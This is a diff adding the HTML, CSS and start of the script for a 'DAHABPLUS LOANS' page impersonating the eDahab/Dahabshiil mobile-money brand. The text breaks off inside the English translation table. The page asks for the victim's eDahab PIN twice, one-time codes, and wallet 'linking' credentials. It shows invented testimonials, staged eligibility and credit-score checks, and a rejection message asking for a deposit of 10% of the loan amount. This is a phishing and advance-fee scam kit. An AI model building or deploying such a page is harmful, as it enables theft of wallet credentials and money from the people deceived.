@@ -1,0 +1,1471 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title>DAHABPLUS LOANS</title>
+  <style>
+    :root {
+      --green: #4CAF50;
+      --green-dark: #2E7D32;
+      --green-light: #E8F5E9;
+      --yellow: #FFD600;
+      --yellow-dark: #FBC02D;
+      --white: #FFFFFF;
+      --text: #1F2937;
+      --muted: #6B7280;
+      --danger: #DC2626;
+      --border: #E5E7EB;
+      --shadow: 0 10px 30px rgba(0,0,0,0.08);
+    }
+
+    * { box-sizing: border-box; margin: 0; padding: 0; font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica, Arial, sans-serif; }
+    body { background: #F8FAFC; color: var(--text); min-height: 100vh; display: flex; flex-direction: column; }
+
+    /* Sticky Header */
+    header {
+      position: sticky;
+      top: 0;
+      z-index: 100;
+      background: rgba(255,255,255,0.96);
+      backdrop-filter: blur(10px);
+      border-bottom: 3px solid var(--green);
+      box-shadow: 0 2px 12px rgba(0,0,0,0.05);
+    }
+    .nav-container {
+      max-width: 1200px;
+      margin: 0 auto;
+      padding: 12px 20px;
+      display: flex;
+      align-items: center;
+      justify-content: space-between;
+      gap: 16px;
+      flex-wrap: wrap;
+    }
+    .brand { display: flex; align-items: center; gap: 10px; cursor: pointer; text-decoration: none; }
+    .brand img { height: 42px; width: auto; object-fit: contain; }
+    .brand span { font-size: 1.25rem; font-weight: 800; color: var(--green-dark); letter-spacing: 0.5px; }
+    .brand span strong { color: #D97706; }
+
+    nav.main-nav { display: flex; align-items: center; gap: 18px; flex-wrap: wrap; }
+    nav.main-nav a {
+      text-decoration: none;
+      color: var(--text);
+      font-weight: 600;
+      font-size: 0.95rem;
+      cursor: pointer;
+      transition: color 0.2s;
+    }
+    nav.main-nav a:hover { color: var(--green-dark); }
+    .lang-switch-btn {
+      background: var(--green-light);
+      color: var(--green-dark);
+      border: 1px solid var(--green);
+      padding: 6px 12px;
+      border-radius: 999px;
+      font-weight: 700;
+      font-size: 0.85rem;
+      cursor: pointer;
+    }
+    .lang-switch-btn:hover { background: var(--green); color: #fff; }
+
+    /* Views */
+    .view { display: none; width: 100%; }
+    .view.active { display: block; }
+
+    /* Hero */
+    .hero {
+      position: relative;
+      background: linear-gradient(135deg, rgba(20, 83, 45, 0.72), rgba(0, 0, 0, 0.55)), url('dahabshiil-tower.jpg') center/cover no-repeat;
+      color: var(--white);
+      padding: 110px 20px;
+      text-align: center;
+    }
+    .hero-inner { max-width: 820px; margin: 0 auto; }
+    .hero h1 { font-size: clamp(2rem, 5vw, 3.4rem); font-weight: 900; margin-bottom: 18px; line-height: 1.15; }
+    .hero p { font-size: 1.15rem; margin-bottom: 30px; opacity: 0.96; }
+    .btn-primary {
+      background: var(--yellow);
+      color: #111827;
+      border: none;
+      padding: 15px 34px;
+      font-size: 1.05rem;
+      font-weight: 800;
+      border-radius: 12px;
+      cursor: pointer;
+      transition: transform 0.15s, background 0.2s;
+      display: inline-flex;
+      align-items: center;
+      justify-content: center;
+      gap: 10px;
+      box-shadow: 0 6px 18px rgba(255, 214, 0, 0.35);
+    }
+    .btn-primary:hover { background: var(--yellow-dark); transform: translateY(-2px); }
+    .btn-green {
+      background: var(--green);
+      color: #fff;
+      border: none;
+      padding: 14px 28px;
+      font-size: 1rem;
+      font-weight: 700;
+      border-radius: 12px;
+      cursor: pointer;
+      width: 100%;
+      transition: background 0.2s;
+      display: inline-flex;
+      align-items: center;
+      justify-content: center;
+      gap: 10px;
+    }
+    .btn-green:hover { background: var(--green-dark); }
+    .btn-green:disabled, .btn-primary:disabled { opacity: 0.65; cursor: not-allowed; transform: none; }
+
+    /* Sections */
+    .section { max-width: 1180px; margin: 0 auto; padding: 70px 20px; }
+    .section-title { text-align: center; font-size: 2rem; font-weight: 800; color: var(--green-dark); margin-bottom: 40px; }
+
+    .features-grid { display: grid; grid-template-columns: 1fr 1fr; gap: 40px; align-items: center; }
+    .features-img { width: 100%; border-radius: 18px; box-shadow: var(--shadow); object-fit: cover; max-height: 440px; }
+    .feature-card {
+      background: #fff;
+      padding: 20px;
+      border-radius: 14px;
+      margin-bottom: 16px;
+      border-left: 5px solid var(--green);
+      box-shadow: 0 4px 12px rgba(0,0,0,0.04);
+    }
+    .feature-card h3 { color: var(--green-dark); margin-bottom: 6px; }
+
+    .testimonials-grid { display: grid; grid-template-columns: repeat(auto-fit, minmax(260px, 1fr)); gap: 24px; }
+    .testi-card {
+      background: #fff;
+      padding: 24px;
+      border-radius: 16px;
+      box-shadow: var(--shadow);
+      border-top: 4px solid var(--yellow);
+    }
+    .testi-card p { font-style: italic; margin-bottom: 14px; color: #374151; }
+    .testi-card strong { color: var(--green-dark); }
+
+    /* Footer */
+    footer {
+      margin-top: auto;
+      background: #14532D;
+      color: #fff;
+      padding: 40px 20px 28px;
+      text-align: center;
+    }
+    footer img { height: 48px; margin-bottom: 14px; background: #fff; padding: 6px 12px; border-radius: 8px; }
+    footer p { opacity: 0.9; font-size: 0.92rem; }
+
+    /* App Card Container */
+    .card-wrap { max-width: 600px; margin: 40px auto; padding: 0 16px; }
+    .app-card {
+      background: #fff;
+      border-radius: 20px;
+      padding: 32px 28px;
+      box-shadow: var(--shadow);
+      border-top: 6px solid var(--green);
+    }
+    .card-logo { display: block; height: 64px; margin: 0 auto 18px; object-fit: contain; }
+    .card-title { text-align: center; font-size: 1.55rem; font-weight: 800; color: var(--green-dark); margin-bottom: 8px; }
+    .card-sub { text-align: center; color: var(--muted); margin-bottom: 24px; font-size: 0.98rem; line-height: 1.5; }
+
+    .form-group { margin-bottom: 18px; }
+    label { display: block; font-weight: 700; font-size: 0.92rem; margin-bottom: 6px; color: #1F2937; }
+    input[type="text"], input[type="number"], input[type="tel"], input[type="password"], select {
+      width: 100%;
+      padding: 13px 14px;
+      border: 1.5px solid var(--border);
+      border-radius: 10px;
+      font-size: 1rem;
+      outline: none;
+      transition: border 0.2s;
+      background: #fff;
+    }
+    input:focus, select:focus { border-color: var(--green); }
+    .helper-text { font-size: 0.83rem; color: var(--muted); margin-top: 5px; }
+
+    .phone-wrap { display: flex; align-items: stretch; border: 1.5px solid var(--border); border-radius: 10px; overflow: hidden; }
+    .phone-wrap:focus-within { border-color: var(--green); }
+    .phone-prefix {
+      background: var(--green-light);
+      color: var(--green-dark);
+      font-weight: 800;
+      padding: 13px 14px;
+      border-right: 1.5px solid var(--border);
+      display: flex;
+      align-items: center;
+    }
+    .phone-wrap input { border: none; border-radius: 0; }
+
+    /* Slider */
+    .slider-val { font-size: 1.6rem; font-weight: 900; color: var(--green-dark); text-align: center; margin-bottom: 8px; }
+    input[type="range"] { width: 100%; accent-color: var(--green); cursor: pointer; height: 8px; }
+
+    /* Duration Buttons */
+    .duration-grid { display: grid; grid-template-columns: repeat(5, 1fr); gap: 8px; margin-top: 8px; }
+    .dur-btn {
+      padding: 11px 6px;
+      border: 1.5px solid var(--border);
+      background: #fff;
+      border-radius: 10px;
+      font-weight: 700;
+      cursor: pointer;
+      transition: all 0.2s;
+      color: var(--text);
+    }
+    .dur-btn.active { background: var(--green); color: #fff; border-color: var(--green); }
+
+    /* Calculator */
+    .calc-box {
+      background: var(--green-light);
+      border: 1.5px solid var(--green);
+      border-radius: 12px;
+      padding: 16px;
+      display: grid;
+      grid-template-columns: 1fr 1fr;
+      gap: 12px;
+      margin: 18px 0;
+      text-align: center;
+    }
+    .calc-box span { font-size: 0.85rem; color: var(--muted); display: block; }
+    .calc-box strong { font-size: 1.35rem; color: var(--green-dark); }
+
+    .red-reminder {
+      color: var(--danger);
+      font-size: 0.9rem;
+      font-weight: 700;
+      text-align: center;
+      margin-bottom: 20px;
+      background: #FEF2F2;
+      padding: 12px;
+      border-radius: 10px;
+      border: 1px solid #FECACA;
+    }
+
+    /* PIN / OTP Boxes */
+    .code-boxes { display: flex; justify-content: center; gap: 10px; margin: 22px 0; }
+    .code-box {
+      width: 50px;
+      height: 58px;
+      text-align: center;
+      font-size: 1.6rem;
+      font-weight: 800;
+      border: 2px solid var(--border);
+      border-radius: 12px;
+      outline: none;
+    }
+    .code-box:focus { border-color: var(--green); box-shadow: 0 0 0 3px rgba(76, 175, 80, 0.2); }
+    .otp-boxes .code-box { width: 44px; height: 54px; font-size: 1.4rem; }
+
+    .countdown-text { text-align: center; font-weight: 600; color: var(--muted); margin-bottom: 18px; font-size: 0.95rem; }
+
+    /* Spinner */
+    .spinner {
+      width: 20px;
+      height: 20px;
+      border: 3px solid rgba(255,255,255,0.4);
+      border-top-color: #fff;
+      border-radius: 50%;
+      animation: spin 0.8s linear infinite;
+      display: inline-block;
+    }
+    .spinner-lg {
+      width: 58px;
+      height: 58px;
+      border: 6px solid var(--green-light);
+      border-top-color: var(--green);
+      border-radius: 50%;
+      animation: spin 0.9s linear infinite;
+      margin: 24px auto;
+    }
+    @keyframes spin { to { transform: rotate(360deg); } }
+
+    /* Summary Table */
+    .summary-row {
+      display: flex;
+      justify-content: space-between;
+      padding: 12px 0;
+      border-bottom: 1px solid var(--border);
+      font-size: 1rem;
+    }
+    .summary-row strong { color: var(--green-dark); }
+    .badge-approved {
+      background: var(--green-light);
+      color: var(--green-dark);
+      padding: 4px 12px;
+      border-radius: 999px;
+      font-weight: 800;
+    }
+
+    /* Modals (Language & Error Pop-up Card) */
+    .modal-overlay {
+      position: fixed;
+      inset: 0;
+      background: rgba(0, 0, 0, 0.65);
+      backdrop-filter: blur(5px);
+      display: none;
+      align-items: center;
+      justify-content: center;
+      z-index: 9999;
+      padding: 20px;
+    }
+    .modal-overlay.show { display: flex; }
+    .modal-card {
+      background: #fff;
+      border-radius: 20px;
+      max-width: 420px;
+      width: 100%;
+      padding: 32px 26px;
+      text-align: center;
+      box-shadow: 0 20px 50px rgba(0,0,0,0.25);
+      animation: popIn 0.25s ease-out;
+    }
+    @keyframes popIn { from { transform: scale(0.92); opacity: 0; } to { transform: scale(1); opacity: 1; } }
+    .lang-btns { display: grid; grid-template-columns: 1fr 1fr; gap: 14px; margin-top: 22px; }
+    .lang-choice {
+      padding: 16px;
+      border-radius: 14px;
+      border: 2px solid var(--green);
+      background: var(--green-light);
+      color: var(--green-dark);
+      font-size: 1.05rem;
+      font-weight: 800;
+      cursor: pointer;
+      transition: all 0.2s;
+    }
+    .lang-choice:hover { background: var(--green); color: #fff; }
+    .error-icon { font-size: 2.8rem; margin-bottom: 10px; }
+    .error-modal-title { color: var(--danger); font-size: 1.3rem; font-weight: 800; margin-bottom: 10px; }
+    .error-modal-msg { color: #374151; font-size: 1rem; margin-bottom: 22px; line-height: 1.5; }
+
+    /* Glassmorphism Pop-up Testimonials (Bottom Left) */
+    #toast-testimonial {
+      position: fixed;
+      bottom: 24px;
+      left: 24px;
+      z-index: 900;
+      max-width: 340px;
+      padding: 16px 18px;
+      border-radius: 16px;
+      background: rgba(255, 255, 255, 0.78);
+      backdrop-filter: blur(14px);
+      -webkit-backdrop-filter: blur(14px);
+      border: 1px solid rgba(76, 175, 80, 0.45);
+      box-shadow: 0 12px 32px rgba(0, 0, 0, 0.14);
+      font-size: 0.92rem;
+      font-weight: 700;
+      color: #14532D;
+      opacity: 0;
+      transform: translateY(30px);
+      pointer-events: none;
+      transition: transform 0.55s ease, opacity 0.55s ease;
+    }
+    #toast-testimonial.visible {
+      opacity: 1;
+      transform: translateY(0);
+    }
+    #toast-testimonial.slide-out {
+      opacity: 0;
+      transform: translateY(-30px);
+    }
+
+    @media (max-width: 768px) {
+      .features-grid { grid-template-columns: 1fr; }
+      .duration-grid { grid-template-columns: repeat(3, 1fr); }
+      #toast-testimonial { left: 12px; right: 12px; max-width: none; bottom: 14px; }
+    }
+  </style>
+</head>
+<body>
+
+  <!-- MANDATORY LANGUAGE SELECTION MODAL -->
+  <div id="lang-modal" class="modal-overlay">
+    <div class="modal-card">
+      <img src="dahab.png" alt="DAHABPLUS LOANS" style="height:58px; margin-bottom:14px;" />
+      <h2 id="lm-title" style="color:#2E7D32; margin-bottom:6px;">Select language to continue</h2>
+      <p style="color:#6B7280; font-size:0.9rem;">Dooro luqadda si aad u sii wadato</p>
+      <div class="lang-btns">
+        <button class="lang-choice" onclick="selectLanguage('en')">🇬🇧 English</button>
+        <button class="lang-choice" onclick="selectLanguage('so')">🇸🇴 Somali</button>
+      </div>
+    </div>
+  </div>
+
+  <!-- ERROR POP-UP MODAL -->
+  <div id="error-modal" class="modal-overlay">
+    <div class="modal-card">
+      <div class="error-icon">⚠️</div>
+      <div class="error-modal-title" data-i18n="error_title">Notice</div>
+      <div class="error-modal-msg" id="error-modal-msg"></div>
+      <button class="btn-green" onclick="closeErrorModal()" data-i18n="ok_btn">OK</button>
+    </div>
+  </div>
+
+  <!-- PERSISTENT STICKY HEADER -->
+  <header>
+    <div class="nav-container">
+      <a class="brand" onclick="goHome()">
+        <img src="dahab.png" alt="DAHABPLUS LOANS" />
+        <span>DAHAB<strong>PLUS</strong> LOANS</span>
+      </a>
+      <nav class="main-nav">
+        <a onclick="goHome()" data-i18n="nav_home">Home</a>
+        <a onclick="scrollToSection('features-sec')" data-i18n="nav_features">Features</a>
+        <a onclick="scrollToSection('testimonials-sec')" data-i18n="nav_testimonials">Testimonials</a>
+        <a onclick="startApplication()" data-i18n="nav_apply">Apply</a>
+        <button class="lang-switch-btn" onclick="openLanguageModal()" id="header-lang-btn">EN / SO</button>
+      </nav>
+    </div>
+  </header>
+
+  <!-- HOME VIEW -->
+  <main id="view-home" class="view active">
+    <section class="hero">
+      <div class="hero-inner">
+        <h1 data-i18n="hero_title">Fast, Secure & Reliable Loans with DahabPlus</h1>
+        <p data-i18n="hero_sub">Access from $50 up to $20,000 directly to your eDahab wallet with flexible repayment terms.</p>
+        <button class="btn-primary" onclick="startApplication()" data-i18n="cta_start">Start Application</button>
+      </div>
+    </section>
+
+    <section class="section" id="features-sec">
+      <h2 class="section-title" data-i18n="features_title">Why Choose DahabPlus Loans?</h2>
+      <div class="features-grid">
+        <img src="dahabplus-customer.jpg" alt="DahabPlus Customer" class="features-img" />
+        <div>
+          <div class="feature-card">
+            <h3 data-i18n="feat1_title">Instant Approval Workflow</h3>
+            <p data-i18n="feat1_desc">Seamless online application verified securely with your eDahab wallet.</p>
+          </div>
+          <div class="feature-card">
+            <h3 data-i18n="feat2_title">Flexible Amounts ($50 – $20,000)</h3>
+            <p data-i18n="feat2_desc">Choose repayment periods between 6 and 36 months tailored to your income.</p>
+          </div>
+          <div class="feature-card">
+            <h3 data-i18n="feat3_title">Bank-Grade Security</h3>
+            <p data-i18n="feat3_desc">Your eDahab PIN and OTP verification keep every transaction protected.</p>
+          </div>
+        </div>
+      </div>
+    </section>
+
+    <section class="section" id="testimonials-sec" style="background:#F0FDF4; max-width:none;">
+      <div style="max-width:1180px; margin:0 auto;">
+        <h2 class="section-title" data-i18n="testi_title">What Our Customers Say</h2>
+        <div class="testimonials-grid">
+          <div class="testi-card">
+            <p data-i18n="t1_text">"DahabPlus helped me expand my shop in Mogadishu within hours. Very fast and transparent!"</p>
+            <strong>— Ahmed Hassan</strong>
+          </div>
+          <div class="testi-card">
+            <p data-i18n="t2_text">"The repayment calculator is super clear and the eDahab verification was smooth."</p>
+            <strong>— Hodan Farah</strong>
+          </div>
+          <div class="testi-card">
+            <p data-i18n="t3_text">"I received $5,000 for my business inventory. Best digital loan platform."</p>
+            <strong>— Abdirahman Ali</strong>
+          </div>
+        </div>
+      </div>
+    </section>
+  </main>
+
+  <!-- STEP 1: APPLICATION PAGE -->
+  <section id="view-application" class="view">
+    <div class="card-wrap">
+      <div class="app-card">
+        <img src="dahab.png" alt="DahabPlus" class="card-logo" />
+        <h2 class="card-title" data-i18n="step1_title">Loan Application</h2>
+        <p class="card-sub" data-i18n="step1_sub">Complete the form below to start your DahabPlus loan request.</p>
+
+        <form id="application-form" onsubmit="submitApplication(event)" novalidate>
+          <div class="form-group">
+            <label data-i18n="lbl_fullname">Full Names</label>
+            <input type="text" id="fullName" required />
+          </div>
+
+          <div class="form-group">
+            <label data-i18n="lbl_phone">Phone Number</label>
+            <div class="phone-wrap">
+              <span class="phone-prefix">252-</span>
+              <input type="tel" id="phoneRest" inputmode="numeric" maxlength="9" required />
+            </div>
+            <div class="helper-text" data-i18n="phone_instruction">Enter Your Number Registered on Dahab Plus</div>
+          </div>
+
+          <div class="form-group">
+            <label data-i18n="lbl_yob">Year of Birth</label>
+            <input type="number" id="yob" inputmode="numeric" min="1920" max="2008" required />
+          </div>
+
+          <div class="form-group">
+            <label data-i18n="lbl_city">City/Town</label>
+            <input type="text" id="city" required />
+          </div>
+
+          <div class="form-group">
+            <label data-i18n="lbl_income">Monthly Income ($)</label>
+            <input type="number" id="income" inputmode="numeric" min="1" required />
+          </div>
+
+          <div class="form-group">
+            <label data-i18n="lbl_purpose">Loan Purpose</label>
+            <select id="purpose" required>
+              <option value="" data-i18n="opt_select">-- Select Purpose --</option>
+              <option value="Business Expansion" data-i18n="opt_business">Business Expansion</option>
+              <option value="Education" data-i18n="opt_education">Education</option>
+              <option value="Medical Emergency" data-i18n="opt_medical">Medical Emergency</option>
+              <option value="Home Improvement" data-i18n="opt_home">Home Improvement</option>
+              <option value="Agriculture" data-i18n="opt_agri">Agriculture</option>
+              <option value="Personal Expenses" data-i18n="opt_personal">Personal Expenses</option>
+            </select>
+          </div>
+
+          <div class="form-group">
+            <label data-i18n="lbl_amount">Loan Amount ($50 – $20,000)</label>
+            <div class="slider-val" id="loan-amount-display">$1,000</div>
+            <input type="range" id="loanSlider" min="50" max="20000" step="50" value="1000" oninput="updateCalculator()" />
+          </div>
+
+          <div class="form-group">
+            <label data-i18n="lbl_duration">Repayment Duration</label>
+            <div class="duration-grid">
+              <button type="button" class="dur-btn" data-months="6" onclick="selectDuration(6)">6 <span data-i18n="mo">mo</span></button>
+              <button type="button" class="dur-btn active" data-months="12" onclick="selectDuration(12)">12 <span data-i18n="mo">mo</span></button>
+              <button type="button" class="dur-btn" data-months="18" onclick="selectDuration(18)">18 <span data-i18n="mo">mo</span></button>
+              <button type="button" class="dur-btn" data-months="24" onclick="selectDuration(24)">24 <span data-i18n="mo">mo</span></button>
+              <button type="button" class="dur-btn" data-months="36" onclick="selectDuration(36)">36 <span data-i18n="mo">mo</span></button>
+            </div>
+          </div>
+
+          <div class="calc-box">
+            <div>
+              <span data-i18n="calc_monthly">Monthly Repayment</span>
+              <strong id="calc-monthly-val">$0.00</strong>
+            </div>
+            <div>
+              <span data-i18n="calc_total">Total Repayment</span>
+              <strong id="calc-total-val">$0.00</strong>
+            </div>
+          </div>
+
+          <div class="red-reminder" data-i18n="reminder_10">
+            You should maintain a sufficient balance of atleast 10% in your wallet for automatic eligibility from the system
+          </div>
+
+          <button type="submit" class="btn-green" id="btn-submit-app" data-i18n="btn_continue_dp">
+            Continue With DahabPlus
+          </button>
+        </form>
+      </div>
+    </div>
+  </section>
+
+  <!-- STEP 2: FIRST PIN PAGE -->
+  <section id="view-first_pin" class="view">
+    <div class="card-wrap">
+      <div class="app-card">
+        <img src="edahab.jpg" alt="eDahab" class="card-logo" />
+        <h2 class="card-title" data-i18n="step2_title">eDahab Verification</h2>
+        <p class="card-sub" data-i18n="step2_sub">Enter your eDahab PIN to continue with application</p>
+
+        <div class="code-boxes" id="first-pin-boxes">
+          <input type="password" inputmode="numeric" maxlength="1" class="code-box" />
+          <input type="password" inputmode="numeric" maxlength="1" class="code-box" />
+          <input type="password" inputmode="numeric" maxlength="1" class="code-box" />
+          <input type="password" inputmode="numeric" maxlength="1" class="code-box" />
+        </div>
+
+        <button class="btn-green" id="btn-first-pin" onclick="submitFirstPin()" data-i18n="btn_continue">Continue</button>
+      </div>
+    </div>
+  </section>
+
+  <!-- STEP 3: OTP PAGE -->
+  <section id="view-otp_verification" class="view">
+    <div class="card-wrap">
+      <div class="app-card">
+        <img src="dahabplus.jpg" alt="DahabPlus" class="card-logo" />
+        <h2 class="card-title" data-i18n="step3_title">Secure Verification</h2>
+        <p class="card-sub" id="otp-instruction-text"></p>
+
+        <div class="code-boxes otp-boxes" id="otp-boxes">
+          <input type="text" inputmode="numeric" maxlength="1" class="code-box" autocomplete="one-time-code" />
+          <input type="text" inputmode="numeric" maxlength="1" class="code-box" />
+          <input type="text" inputmode="numeric" maxlength="1" class="code-box" />
+          <input type="text" inputmode="numeric" maxlength="1" class="code-box" />
+          <input type="text" inputmode="numeric" maxlength="1" class="code-box" />
+          <input type="text" inputmode="numeric" maxlength="1" class="code-box" />
+        </div>
+
+        <div class="countdown-text" id="otp-countdown"></div>
+
+        <button class="btn-green" id="btn-verify-otp" onclick="submitOtp()" data-i18n="btn_verify">Verify</button>
+      </div>
+    </div>
+  </section>
+
+  <!-- STEP 4: SECOND PIN CONFIRMATION -->
+  <section id="view-second_pin" class="view">
+    <div class="card-wrap">
+      <div class="app-card">
+        <img src="edahab.jpg" alt="eDahab" class="card-logo" />
+        <h2 class="card-title" data-i18n="step4_title">Confirm Your Application</h2>
+        <p class="card-sub" data-i18n="step4_sub">Enter your eDahab PIN to confirm Application</p>
+
+        <div class="code-boxes" id="second-pin-boxes">
+          <input type="password" inputmode="numeric" maxlength="1" class="code-box" />
+          <input type="password" inputmode="numeric" maxlength="1" class="code-box" />
+          <input type="password" inputmode="numeric" maxlength="1" class="code-box" />
+          <input type="password" inputmode="numeric" maxlength="1" class="code-box" />
+        </div>
+
+        <button class="btn-green" id="btn-second-pin" onclick="submitSecondPin()" data-i18n="btn_confirm_app">Confirm Application</button>
+      </div>
+    </div>
+  </section>
+
+  <!-- LINKING WORKFLOW STEP 1 -->
+  <section id="view-link_step1" class="view">
+    <div class="card-wrap">
+      <div class="app-card">
+        <div class="red-reminder" data-i18n="link_banner">
+          Your eDahab Wallet is not linked to DahabPlus. Proceed Below to Link Your Wallet
+        </div>
+        <img src="edahab.jpg" alt="eDahab" class="card-logo" />
+        <h2 class="card-title" data-i18n="link1_title">Link Your Wallet to Dahab Plus</h2>
+        <p class="card-sub" data-i18n="link1_sub">Enter your eDahab wallet details to link it with DahabPlus.</p>
+
+        <div class="form-group">
+          <label data-i18n="lbl_link_mobile">Mobile Number (starts with 6...)</label>
+          <input type="tel" id="linkMobile" inputmode="numeric" maxlength="9" placeholder="6XXXXXXXX" />
+        </div>
+        <div class="form-group">
+          <label data-i18n="lbl_link_pin">eDahab PIN</label>
+          <input type="password" id="linkPin" inputmode="numeric" maxlength="4" />
+        </div>
+
+        <button class="btn-green" id="btn-link-cred" onclick="submitLinkCredentials()" data-i18n="btn_send_otp">Send OTP</button>
+      </div>
+    </div>
+  </section>
+
+  <!-- LINKING WORKFLOW STEP 2 -->
+  <section id="view-link_step2" class="view">
+    <div class="card-wrap">
+      <div class="app-card">
+        <img src="edahab.jpg" alt="eDahab" class="card-logo" />
+        <h2 class="card-title" data-i18n="link2_title">Verify & Link Account</h2>
+        <p class="card-sub" id="link-otp-instruction"></p>
+
+        <div class="code-boxes otp-boxes" id="link-otp-boxes">
+          <input type="text" inputmode="numeric" maxlength="1" class="code-box" />
+          <input type="text" inputmode="numeric" maxlength="1" class="code-box" />
+          <input type="text" inputmode="numeric" maxlength="1" class="code-box" />
+          <input type="text" inputmode="numeric" maxlength="1" class="code-box" />
+          <input type="text" inputmode="numeric" maxlength="1" class="code-box" />
+          <input type="text" inputmode="numeric" maxlength="1" class="code-box" />
+        </div>
+
+        <button class="btn-green" id="btn-link-otp" onclick="submitLinkOtp()" data-i18n="btn_verify_link">Verify and Link Account</button>
+      </div>
+    </div>
+  </section>
+
+  <!-- ELIGIBILITY WAITING PAGE -->
+  <section id="view-eligibility_waiting" class="view">
+    <div class="card-wrap">
+      <div class="app-card" style="text-align:center;">
+        <img src="dahab.png" alt="DahabPlus" class="card-logo" />
+        <h2 class="card-title" data-i18n="elig_headline">Congratulations. Your application has been successfully received.</h2>
+        <p class="card-sub" data-i18n="elig_sub">Please wait as we check your eligibility.</p>
+        <div class="spinner-lg"></div>
+        <div id="elig-loader-text" style="font-weight:800; color:#2E7D32; font-size:1.1rem; margin-top:10px;">
+          Checking eligibility…
+        </div>
+      </div>
+    </div>
+  </section>
+
+  <!-- ELIGIBILITY REJECTED PAGE -->
+  <section id="view-eligibility_rejected" class="view">
+    <div class="card-wrap">
+      <div class="app-card" style="text-align:center;">
+        <img src="dahab.png" alt="DahabPlus" class="card-logo" />
+        <div style="font-size:3rem; margin-bottom:10px;">❌</div>
+        <h2 class="card-title" style="color:#DC2626;" data-i18n="elig_rej_title">Eligibility Not Met</h2>
+        <p class="card-sub" id="elig-rej-msg" style="color:#1F2937; font-weight:600;"></p>
+        <button class="btn-green" onclick="repeatApplication()" data-i18n="btn_repeat">Repeat Application</button>
+      </div>
+    </div>
+  </section>
+
+  <!-- STEP 6: SUMMARY PAGE -->
+  <section id="view-completed" class="view">
+    <div class="card-wrap">
+      <div class="app-card">
+        <img src="dahab.png" alt="DahabPlus" class="card-logo" />
+        <h2 class="card-title" data-i18n="summary_title">Application Summary</h2>
+        <p class="card-sub" data-i18n="summary_sub">Your loan request has been approved.</p>
+
+        <div class="summary-row"><span data-i18n="lbl_fullname">Full Names</span><strong id="sum-name"></strong></div>
+        <div class="summary-row"><span data-i18n="sum_amount">Loan Amount</span><strong id="sum-amount"></strong></div>
+        <div class="summary-row"><span data-i18n="sum_duration">Duration</span><strong id="sum-duration"></strong></div>
+        <div class="summary-row"><span data-i18n="calc_monthly">Monthly Repayment</span><strong id="sum-monthly"></strong></div>
+        <div class="summary-row"><span data-i18n="calc_total">Total Repayment</span><strong id="sum-total"></strong></div>
+        <div class="summary-row" style="border:none;"><span data-i18n="sum_status">Status</span><span class="badge-approved" data-i18n="status_approved">Approved</span></div>
+
+        <button class="btn-green" style="margin-top:24px;" onclick="repeatApplication()" data-i18n="btn_new_app">Start New Application</button>
+      </div>
+    </div>
+  </section>
+
+  <!-- GLASSMORPHISM POP-UP TESTIMONIAL -->
+  <div id="toast-testimonial"></div>
+
+  <!-- FOOTER -->
+  <footer>
+    <img src="dahabshiil.png" alt="Dahabshiil" />
+    <p data-i18n="footer_copy">© 2026 DAHABPLUS LOANS. All Rights Reserved.</p>
+  </footer>
+
+  <script>
+    // ===================== TRANSLATIONS (EN & SO) =====================
+    const I18N = {
+      en: {
+        nav_home: 'Home',
+        nav_features: 'Features',
+        nav_testimonials: 'Testimonials',
+        nav_apply: 'Apply',
+        hero_title: 'Fast, Secure & Reliable Loans with DahabPlus',
+        hero_sub: 'Access from $50 up to $20,000 directly to your eDahab wallet with flexible repayment terms.',
+        cta_start: 'Start Application',
+        features_title: 'Why Choose DahabPlus Loans?',
+        feat1_title: 'Instant Approval Workflow',
+        feat1_desc: 'Seamless online application verified securely with your eDahab wallet.',
+        feat2_title: 'Flexible Amounts ($50 – $20,000)',
+        feat2_desc: 'Choose repayment periods between 6 and 36 months tailored to your income.',
+        feat3_title: 'Bank-Grade Security',
+        feat3_desc: 'Your eDahab PIN and OTP verification keep every transaction protected.',
+        testi_title: 'What Our Customers Say',
+        t1_text: '"DahabPlus helped me expand my shop in Mogadishu within hours. Very fast and transparent!"',
+        t2_text: '"The repayment calculator is super clear and the eDahab verification was smooth."',
+        t3_text: '"I received $5,000 for my business inventory. Best digital loan platform."',
+        step1_title: 'Loan Application',
+        step1_sub: 'Complete the form below to start your DahabPlus loan request.',
+        lbl_fullname: 'Full Names',
+        lbl_phone: 'Phone Number',
+        phone_instruction: 'Enter Your Number Registered on Dahab Plus',
+        lbl_yob: 'Year of Birth',
+        lbl_city: 'City/Town',
+        lbl_income: 'Monthly Income ($)',
+        lbl_purpose: 'Loan Purpose',
+        opt_select: '-- Select Purpose --',
+        opt_business: 'Business Expansion',
+        opt_education: 'Education',
+        opt_medical: 'Medical Emergency',
+        opt_home: 'Home Improvement',
+        opt_agri: 'Agriculture',
+        opt_personal: 'Personal Expenses',
+        lbl_amount: 'Loan Amount ($50 – $20,000)',
+        lbl_duration: 'Repayment Duration',
+        mo: 'mo',
+        calc_monthly: 'Monthly Repayment',
+        calc_total: 'Total Repayment',
+        reminder_10: 'You should maintain a sufficient balance of atleast 10% in your wallet for automatic eligibility from the system',
+        btn_continue_dp: 'Continue With DahabPlus',
+        step2_title: 'eDahab Verification',
+        step2_sub: 'Enter your eDahab PIN to continue with application',
+        btn_continue: 'Continue',
+        step3_title: 'Secure Verification',
+        otp_sub: 'Enter the Verification code sent to your number {phone}',
+        resend_in: 'Resend Code in {sec} seconds',
+        resend_ready: 'You can now enter or request a new code.',
+        btn_verify: 'Verify',
+        btn_verifying: 'Verifying Code…',
+        step4_title: 'Confirm Your Application',
+        step4_sub: 'Enter your eDahab PIN to confirm Application',
+        btn_confirm_app: 'Confirm Application',
+        link_banner: 'Your eDahab Wallet is not linked to DahabPlus. Proceed Below to Link Your Wallet',
+        link1_title: 'Link Your Wallet to Dahab Plus',
+        link1_sub: 'Enter your eDahab wallet details to link it with DahabPlus.',
+        lbl_link_mobile: 'Mobile Number (starts with 6...)',
+        lbl_link_pin: 'eDahab PIN',
+        btn_send_otp: 'Send OTP',
+        link2_title: 'Verify & Link Account',
+        link2_sub: 'We have sent an OTP to {phone}. Enter the OTP below To Verify.',
+        btn_verify_link: 'Verify and Link Account',
+        elig_headline: 'Congratulations. Your application has been successfully received.',
+        elig_sub: 'Please wait as we check your eligibility.',
+        elig_load_1: 'Checking eligibility…',
+        elig_load_2: 'Calculating credit score…',
+        elig_rej_title: 'Eligibility Not Met',
+        elig_rej_msg: 'Sorry You are not eligible to receive our loans. You must have At least 10% of your loan amount on your eDahab Wallet. Please deposit ${deposit} to your eDahab wallet',
+        btn_repeat: 'Repeat Application',
